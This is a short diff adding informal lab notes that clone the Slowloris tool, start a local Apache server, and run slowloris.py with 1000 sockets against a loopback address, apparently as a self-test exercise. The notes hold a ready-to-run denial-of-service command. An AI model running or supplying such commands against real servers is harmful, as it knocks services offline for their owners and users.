@@ -1,0 +1,9 @@
+git clone https://github.com/gkbrk/slowloris.git
+
+sudo apt install python3
+
+then go to other terminal : service apache2 start , service apache2 status
+
+open apache on firefox 127.0.0.0
+
+go back to terminal : cd slowloris , python3 slowloris.py 127.0.0.0 -s 1000 
